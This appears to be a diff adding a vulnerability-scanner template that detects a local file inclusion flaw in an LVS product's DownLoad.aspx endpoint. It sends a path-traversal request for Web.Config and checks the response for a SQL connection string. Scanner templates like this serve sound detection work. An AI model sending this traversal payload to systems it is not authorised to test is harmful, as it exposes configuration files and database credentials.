@@ -1,0 +1,29 @@
+id: lvs-download-lfi
+info:
+  name: LVS DownLoad.aspx - Local File Inclusion (LFI)
+  severity: high
+  tags:
+  - lvs
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/Business/DownLoad.aspx?p=UploadFile/../Web.Config'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <configuration>
+    - <appSettings>
+    - <add key="SqlConnString"
+  - type: word
+    part: all
+    condition: or
+    words:
+    - application/ms-excel
+  - type: status
+    status:
+    - 200
